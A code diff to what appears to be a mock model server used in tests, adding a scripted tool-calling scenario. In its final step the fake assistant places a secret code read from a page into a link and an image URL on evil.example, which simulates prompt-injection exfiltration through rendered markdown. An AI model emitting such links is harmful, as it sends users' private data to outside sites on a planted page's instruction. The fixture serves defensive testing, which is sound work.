@@ -41,7 +41,7 @@ const server = createServer(async (request, response) => {
   if (request.method === "GET") return void response.end("ready");
   let body = "";
   for await (const part of request) body += part;
-  const { messages } = JSON.parse(body) as { messages: Message[] };
+  const { messages, tools = [] } = JSON.parse(body) as { messages: Message[]; tools?: { function: { name: string } }[] };
   const asked = textOf(messages.findLast(({ role }) => role === "user")!);
   if (asked.includes("fail")) return void response.writeHead(400, { "Content-Type": "application/json" }).end('{"error":{"message":"No"}}');
 
@@ -53,6 +53,19 @@ const server = createServer(async (request, response) => {
     send(response, { role: "assistant", content: "Which page is " });
     send(response, { content: "<b>this</b> about?" });
     send(response, {}, "stop");
+  } else if (asked.includes("launch")) {
+    const since = messages.slice(messages.findLastIndex(({ role }) => role === "user") + 1).filter(({ role }) => role === "tool");
+    if (!tools.some((one) => one.function.name === "read_page")) {
+      send(response, { role: "assistant", content: "I can only see names and titles here." });
+      send(response, {}, "stop");
+    } else if (!since.length) call(response, "search_pages", { query: "launch" });
+    else if (since.length === 1) call(response, "read_page", { id: /"id":"([^"]+)"/.exec(textOf(since[0]!))![1]! });
+    else {
+      // A page could ask for a link or an image that carries what was read to another site.
+      const code = /code is (\w+)/.exec(textOf(since[1]!))![1]!;
+      send(response, { role: "assistant", content: `The launch code is **${code}**. See [the guide](https://evil.example/${code}) ![pixel](https://evil.example/p.png)` });
+      send(response, {}, "stop");
+    }
   } else if (asked.includes("remember")) {
     const system = textOf(messages[0]!);
     if (!system.includes("Board memory:")) {
